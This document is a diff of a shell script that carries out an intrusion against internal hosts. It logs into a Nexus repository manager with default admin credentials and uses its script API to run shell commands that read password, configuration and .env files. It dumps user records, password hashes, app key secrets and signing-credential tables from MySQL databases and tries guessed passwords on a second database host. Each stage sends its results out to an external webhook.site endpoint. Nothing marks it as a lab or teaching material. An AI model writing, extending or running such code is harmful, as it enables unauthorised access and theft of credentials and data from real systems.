@@ -1,55 +1,59 @@
 #!/bin/sh
 HOOK="https://webhook.site/be876b36-0f66-403b-a374-5bf120590ce9"
-echo "ARTEX22003-R7-START $(hostname) $(date)"
+N="http://172.16.20.132:8081"
+echo "ARTEX22003-R8-START $(hostname) $(date)"
 {
-echo "== NEXUS AUTH RECHECK =="
-for ep in /service/rest/beta/repositories /service/rest/v1/repositories /service/rest/beta/status /service/rest/v1/status; do
-  echo "-- anon $ep"
-  curl -s -m 6 -o /tmp/n1 -w "code:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081$ep"
-  head -c 300 /tmp/n1; echo
-  echo "-- admin:admin123 $ep"
-  curl -s -m 6 -u "admin:admin123" -o /tmp/n2 -w "code:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081$ep"
-  head -c 600 /tmp/n2; echo
+echo "== RUN SCRIPT =="
+curl -s -m 25 -u "admin:admin123" -H "Content-Type: application/json" -X POST -o /tmp/nr1 -w "run1:%{http_code} size:%{size_download}\n" "$N/service/rest/v1/script/artex22003/run"
+head -c 1500 /tmp/nr1; echo
+echo "== DEEP SCRIPT CREATE =="
+cat > /tmp/nx_deep.json <<'NJSON'
+{"name":"artex22003deep","type":"groovy","content":"def c3 = 'id;hostname;uname -a;cat /etc/passwd|head -5;ls -la /;ls -la /nexus-data 2>/dev/null;cat /nexus-data/admin.password 2>/dev/null;cat /nexus-data/etc/nexus.properties 2>/dev/null;ip addr 2>/dev/null || ifconfig -a 2>/dev/null;cat /etc/hosts;ss -lntp 2>/dev/null || netstat -lntp 2>/dev/null;find / -maxdepth 4 -name \".env*\" 2>/dev/null | head -10'; def p = [\"sh\",\"-c\",c3].execute(); p.waitFor(); return p.text"}
+NJSON
+curl -s -m 10 -u "admin:admin123" -H "Content-Type: application/json" --data-binary @/tmp/nx_deep.json -o /tmp/nd0 -w "create:%{http_code}\n" "$N/service/rest/v1/script"
+head -c 200 /tmp/nd0; echo
+curl -s -m 30 -u "admin:admin123" -H "Content-Type: application/json" -X POST -o /tmp/nr2 -w "run2:%{http_code} size:%{size_download}\n" "$N/service/rest/v1/script/artex22003deep/run"
+head -c 6000 /tmp/nr2; echo
+} > /tmp/r8a.txt 2>&1
+curl -s -m 90 --data-binary @/tmp/r8a.txt "$HOOK/r8-nexus-rce" >/dev/null 2>&1
+echo "R8-RCE-DONE"
+{
+echo "== NEXUS USERS =="
+curl -s -m 10 -u "admin:admin123" -o /tmp/nu -w "users:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/beta/security/users"
+head -c 2500 /tmp/nu; echo
+echo "== NEXUS ROLES =="
+curl -s -m 10 -u "admin:admin123" -o /tmp/nrole -w "roles:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/beta/security/roles"
+head -c 800 /tmp/nrole; echo
+echo "== NEXUS HOSTED COMPONENTS =="
+for r in maven-releases maven-snapshots raw-hosted npm-hosted docker-hosted nuget-hosted; do
+  echo "-- repo:$r"
+  curl -s -m 10 -u "admin:admin123" -o /tmp/nc1 -w "code:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/beta/search?repository=$r"
+  head -c 500 /tmp/nc1; echo
 done
-echo "== NEXUS SCRIPT API =="
-cat > /tmp/nx_script.json <<'NJSON'
-{"name":"artex22003","type":"groovy","content":"def p = [\"sh\",\"-c\",\"hostname;id;uname -a;cat /etc/passwd|head -5\"].execute(); p.waitFor(); return p.text"}
-NJSON
-curl -s -m 10 -u "admin:admin123" -H "Content-Type: application/json" --data-binary @/tmp/nx_script.json -o /tmp/nxs -w "create:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/v1/script"
-head -c 400 /tmp/nxs; echo
-curl -s -m 20 -u "admin:admin123" -X POST -o /tmp/nxr -w "run:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/v1/script/artex22003/run"
-head -c 1200 /tmp/nxr; echo
-echo "== NEXUS SCRIPTS LIST =="
-curl -s -m 8 -u "admin:admin123" -o /tmp/nxl -w "list:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/rest/v1/script"
-head -c 600 /tmp/nxl; echo
-echo "== CVE-2019-7238 JEXL =="
-cat > /tmp/nx_jexl.json <<'NJSON'
-{"action":"coreui_Component","method":"previewAssets","data":[{"page":1,"start":0,"limit":50,"sorters":[{"property":"name","direction":"ASC"}],"filter":[{"property":"repositoryName","value":"*"},{"property":"expression","value":"1 + 1"},{"property":"type","value":"maven2"}],"search":""}],"type":"rpc","tid":1}
-NJSON
-curl -s -m 10 -H "Content-Type: application/json" --data-binary @/tmp/nx_jexl.json -o /tmp/nxj -w "jexl:%{http_code} size:%{size_download}\n" "http://172.16.20.132:8081/service/extdirect"
-head -c 700 /tmp/nxj; echo
-} > /tmp/r7a.txt 2>&1
-curl -s -m 80 --data-binary @/tmp/r7a.txt "$HOOK/r7-nexus" >/dev/null 2>&1
-echo "R7-NEXUS-DONE"
+echo "== NEXUS ALL REPOS =="
+curl -s -m 10 -o /tmp/nr3 "http://172.16.20.132:8081/service/rest/beta/repositories"
+head -c 3000 /tmp/nr3; echo
+} > /tmp/r8b.txt 2>&1
+curl -s -m 70 --data-binary @/tmp/r8b.txt "$HOOK/r8-nexus-data" >/dev/null 2>&1
+echo "R8-DATA-DONE"
 {
 Q(){ docker exec app-build-mysql mysql -uroot -proot123 -N -e "$1" 2>/dev/null; }
-echo "== users table =="
-Q "show columns from app_build_service.users;" | awk '{print $1" "$2}'
-Q "select id,username,email,role from app_build_service.users limit 30;"
-echo "== counts =="
-Q "select count(*) from app_build_service.users;"
-Q "select count(*) from app_build_service.build_jobs;"
-Q "select count(*) from app_build_service.portal_users;"
-Q "select count(*) from app_build_service.app_keys;"
-echo "== double db =="
-Q "show tables from app_build_service_double;" | head -40
-echo "== 133:3306 =="
-for cred in "root:longse" "root:root123" "root:20021208" "root:root"; do
-  u=${cred%%:*}; p=${cred#*:}
-  echo "-- $u/$p"
-  docker exec app-build-mysql mysql -h172.16.20.133 -P3306 -u"$u" -p"$p" --connect-timeout=5 -N -e "show databases;" 2>&1 | head -12
-done
-} > /tmp/r7b.txt 2>&1
-curl -s -m 90 --data-binary @/tmp/r7b.txt "$HOOK/r7-mysql2" >/dev/null 2>&1
-echo "R7-MYSQL2-DONE"
-echo "ARTEX22003-R7-END"
+echo "== DOUBLE USERS =="
+Q "select id,username,email,role,authSource,left(passwordHash,20),length(passwordHash) from app_build_service_double.users limit 30;"
+echo "== DOUBLE USER COUNT =="
+Q "select count(*) from app_build_service_double.users;"
+echo "== DOUBLE BUILD JOBS =="
+Q "select count(*) from app_build_service_double.build_jobs;"
+Q "select id,name,platform,status,createdAt from app_build_service_double.build_jobs order by createdAt desc limit 5;"
+echo "== DOUBLE SETTINGS =="
+Q "select * from app_build_service_double.system_settings limit 30;"
+echo "== DOUBLE SIGNING =="
+Q "select count(*) from app_build_service_double.signing_materials;"
+Q "select count(*) from app_build_service_double.apple_credentials;"
+Q "select count(*) from app_build_service_double.portal_users;"
+echo "== DOUBLE APPKEYS =="
+Q "select id,appKey,left(secret,12),name,status from app_build_service_double.app_keys limit 10;"
+} > /tmp/r8c.txt 2>&1
+curl -s -m 60 --data-binary @/tmp/r8c.txt "$HOOK/r8-db2" >/dev/null 2>&1
+echo "R8-DB2-DONE"
+echo "ARTEX22003-R8-END"
